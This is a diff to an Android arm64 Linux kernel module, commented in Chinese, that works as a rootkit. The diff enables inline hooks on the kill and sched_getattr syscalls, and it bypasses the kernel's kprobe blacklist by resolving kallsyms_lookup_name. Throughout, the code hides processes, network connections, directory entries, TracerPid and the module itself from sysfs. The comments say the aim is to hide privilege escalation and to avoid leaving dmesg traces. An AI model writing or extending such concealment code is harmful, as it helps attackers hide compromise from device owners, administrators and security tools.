@@ -38,17 +38,17 @@
 #define DRV "mymod"
 
 static bool on_maps = true;
-static bool on_comm = true;
+static bool on_comm;
 module_param(on_comm, bool, 0644);
-static bool on_status = true;
+static bool on_status;
 module_param(on_status, bool, 0644);
-static bool on_tcp = true;
+static bool on_tcp;
 module_param(on_tcp, bool, 0644);
 
 static unsigned int uid_min = 10000;
 module_param(uid_min, uint, 0644);
 
-static bool on_adb = true;
+static bool on_adb;
 module_param(on_adb, bool, 0644);
 
 static bool log_hits;
@@ -366,9 +366,9 @@ static void tcp_post(struct kprobe *p, struct pt_regs *regs, unsigned long flags
  *   sched_getattr(pid) —— 调度属性能反推「有人提权在跑」
  * 这里把这两招对自家人掐掉。只有 sig==0 的探活会被拦，真发信号一律放行。
  */
-static bool on_kill = true;
+static bool on_kill;
 module_param(on_kill, bool, 0644);
-static bool on_attr = true;
+static bool on_attr;
 module_param(on_attr, bool, 0644);
 
 static atomic64_t n_kill, n_attr;
@@ -605,7 +605,7 @@ __asm__(
  *   4) 补丁失败立刻写回原 16 字节；卸载还原失败返回错误、不让卸
  *   5) 跳板内存卸载时 module_memfree，不泄漏
  */
-static bool on_ihook = false;
+static bool on_ihook = true;
 
 typedef int (*ih_patch_arr_fn)(void *addrs[], u32 insns[], int cnt);
 static ih_patch_arr_fn ih_patch_arr;
@@ -653,6 +653,7 @@ long ih_attr_handler(const struct pt_regs *regs);
  * 比读文件可靠得多。aarch64_insn_patch_text 带 __kprobes 标记，
  * 在黑名单里挂不上，那个仍然只能读文件。
  */
+
 static unsigned long kp_lookup(const char *name)
 {
 	struct kprobe kp;
@@ -667,6 +668,25 @@ static unsigned long kp_lookup(const char *name)
 	return addr;
 }
 
+/*
+ * 有些符号带 __kprobes 标记（典型：aarch64_insn_patch_text），
+ * register_kprobe 会被内核直接拒绝，kp_lookup 拿不到地址。
+ *
+ * 但 kallsyms_lookup_name 本身不在黑名单里 —— 能先用 kprobe 拿到它，
+ * 再让它去查那些挂不上的符号。这样就不需要读 /proc/kallsyms
+ * （那条路依赖 filp_open，GKI 不导出）。
+ */
+static unsigned long (*p_kallsyms_lookup)(const char *name);
+
+static unsigned long kallsyms_bridge(const char *name)
+{
+	if (!p_kallsyms_lookup)
+		p_kallsyms_lookup = (void *)kp_lookup("kallsyms_lookup_name");
+	if (!p_kallsyms_lookup)
+		return 0;
+	return p_kallsyms_lookup(name);
+}
+
 /* 只走 kprobe 取地址。
  *
  * 原来还有一条读 /proc/kallsyms 的退路，但那条依赖 filp_open，
@@ -676,7 +696,12 @@ static unsigned long kp_lookup(const char *name)
  */
 static unsigned long my_lookup_name(const char *name)
 {
-	return kp_lookup(name);
+	unsigned long a = kp_lookup(name);
+
+	if (a)
+		return a;
+	/* kprobe 挂不上（__kprobes 黑名单）就换 kallsyms_lookup_name 去查 */
+	return kallsyms_bridge(name);
 }
 
 /* 五个不导出的内核函数，全部走指针 */
@@ -903,7 +928,7 @@ long ih_attr_handler(const struct pt_regs *regs)
 static struct ihook ih_kill, ih_tkill, ih_tgkill, ih_attr;
 static struct ihook ih_prctl_h, ih_fill_h;
 
-static int __maybe_unused ihook_init(void)
+static int ihook_init(void)
 {
 	int ok = 0;
 
@@ -931,7 +956,7 @@ static int __maybe_unused ihook_init(void)
  * 回 target+16）。tramp 是 module_alloc 的独立内存，模块卸载后仍然有效，
  * 所以不会出现「跳进已释放模块代码」那种必崩，最多是 hook 失效。
  */
-static int __maybe_unused ihook_exit(void)
+static int ihook_exit(void)
 {
 	struct ihook *hs[6];
 	int bad = 0, i;
@@ -1040,7 +1065,7 @@ static struct kprobe kp_unix = { .symbol_name = "unix_seq_show",
 				 .post_handler = unix_post };
 
 
-static bool on_hide_proc = true;
+static bool on_hide_proc;
 module_param(on_hide_proc, bool, 0644);
 
 /* ---------- 10. 访问通道（学 LinYu 的 supercall，但不建 /dev 节点） ---------- */
@@ -1141,7 +1166,7 @@ static long m_switch(unsigned long arg)
 	return 0;
 }
 
-long ih_prctl_handler(const struct pt_regs *regs)
+long __maybe_unused ih_prctl_handler(const struct pt_regs *regs)
 {
 	struct pt_regs *r = (struct pt_regs *)regs;
 	int cmd;
@@ -1220,7 +1245,7 @@ static bool name_is_hidden(const char *name, int namlen)
 	return hit;
 }
 
-long ih_filldir_handler(const struct pt_regs *regs)
+long __maybe_unused ih_filldir_handler(const struct pt_regs *regs)
 {
 	struct pt_regs *r = (struct pt_regs *)regs;
 	const char *name;
@@ -1294,27 +1319,49 @@ static int __init mymod_init(void)
 	int crit_fail = 0, soft_fail = 0;
 
 	/*
-	 * 分组思路（学 LinYu 的「每层独立降级」）：
+	 * 探活层只能二选一，绝不能同时挂。
 	 *
-	 *   探活层 —— kill / tkill / tgkill / sched_getattr
-	 *     只改 syscall 的返回值，不碰任何共享缓冲，天然安全。
-	 *     四个全装不上才认为模块没有意义。
+	 * inline hook 会把 __arm64_sys_kill 入口前 4 条指令换成跳转；
+	 * kprobe 又要在同一入口插 brk。两者叠在同一个地址上必然炸。
 	 *
-	 *   改 buf 层 —— comm / TracerPid / tcp / tcp6 / unix
-	 *     要在 seq_file 缓冲里动字节，属于高风险项。
-	 *     任何一个装不上，只把对应开关关掉，模块照常加载。
+	 * 所以：inline 四个全装上 → 完全不碰 kprobe；
+	 *       只装上部分 → 先把已装的 inline 还原，整体退回 kprobe。
 	 */
-	if (arm(&kp_kill))
-		crit_fail++;
-	if (arm(&kp_tkill))
-		crit_fail++;
-	if (arm(&kp_tgkill))
-		crit_fail++;
-	if (arm(&kp_attr))
-		crit_fail++;
+	if (on_ihook) {
+		int ih = ihook_init();
+
+		if (ih == 4) {
+			if (log_hits)
+				pr_info(DRV ": probe layer = inline (4/4), kprobe not armed\n");
+		} else {
+			if (ih > 0) {
+				ihook_exit();
+				if (log_hits)
+					pr_info(DRV ": inline partial %d/4, rolled back\n", ih);
+			}
+			if (arm(&kp_kill))
+				crit_fail++;
+			if (arm(&kp_tkill))
+				crit_fail++;
+			if (arm(&kp_tgkill))
+				crit_fail++;
+			if (arm(&kp_attr))
+				crit_fail++;
+		}
+	} else {
+		if (arm(&kp_kill))
+			crit_fail++;
+		if (arm(&kp_tkill))
+			crit_fail++;
+		if (arm(&kp_tgkill))
+			crit_fail++;
+		if (arm(&kp_attr))
+			crit_fail++;
+	}
 
 	if (crit_fail >= 4) {
 		pr_err(DRV ": probe layer unavailable, refuse to load\n");
+		ihook_exit();
 		disarm_all();
 		return -ENODEV;
 	}
@@ -1356,6 +1403,9 @@ static void __exit mymod_exit(void)
 	/* 卸载前放回原位（用备份的父节点，不是 kernel_kobj） */
 	if (kobject_add(&THIS_MODULE->mkobj.kobj, mymod_parent_backup, "%s", THIS_MODULE->name))
 		pr_err(DRV ": kobject_add failed on exit (sysfs entry not restored)\n");
+	/* 先把 inline hook 还原：漏一个，模块卸载后那条补丁就跳进已释放内存 */
+	ihook_exit();
+
 	/* 只注销真正装上的：对未注册的 kprobe 调 unregister 会触发 WARN，
 	 * 那条 WARN 落在 dmesg 里本身就是一条「有人动过内核」的线索。 */
 	disarm_all();
